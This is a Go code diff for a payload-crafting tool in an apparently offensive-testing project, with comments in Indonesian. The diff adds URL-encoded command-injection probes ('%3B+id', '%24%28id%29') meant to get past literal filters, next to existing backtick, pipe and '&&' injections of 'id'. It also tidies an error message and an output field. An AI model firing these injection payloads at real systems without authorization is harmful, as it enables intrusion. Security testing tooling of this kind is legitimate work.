@@ -12,6 +12,7 @@ import (
 	"context"
 	"fmt"
 	"sort"
+	"strings"
 
 	"agent1337/internal/registry"
 )
@@ -51,6 +52,8 @@ var payloadCorpus = map[string][]payloadEntry{
 		{"`id`", "uid= di response", "backtick"},
 		{"| id", "uid= di response", "pipe"},
 		{"&& id", "uid= di response", "chaining"},
+		{"%3B+id", "uid= di response", "bentuk URL-encoded dari separator (untuk filter literal)"},
+		{"%24%28id%29", "uid= di response", "bentuk URL-encoded dari substitusi"},
 	},
 }
 
@@ -86,7 +89,12 @@ func runPayloadCraft(_ context.Context, in registry.Input, ev registry.Emitter) 
 	kind, _ := in.Params["kind"].(string)
 	entries, ok := payloadCorpus[kind]
 	if !ok {
-		return registry.Output{}, fmt.Errorf("kind %q tidak dikenal (sqli|ssti|ssrf|cmd)", kind)
+		known := make([]string, 0, len(payloadCorpus))
+		for k := range payloadCorpus {
+			known = append(known, k)
+		}
+		sort.Strings(known)
+		return registry.Output{}, fmt.Errorf("kind %q tidak dikenal (pilihan: %s)", kind, strings.Join(known, ", "))
 	}
 
 	notes := make([]string, 0, len(entries))
@@ -105,8 +113,7 @@ func runPayloadCraft(_ context.Context, in registry.Input, ev registry.Emitter) 
 		Status:   "ok",
 		Counters: map[string]int64{"payloads": int64(len(entries))},
 		Fields: map[string]any{
-			"kind":     kind,
-			"payloads": samples,
+			"kind": kind,
 		},
 		Samples: samples,
 		Notes:   notes,
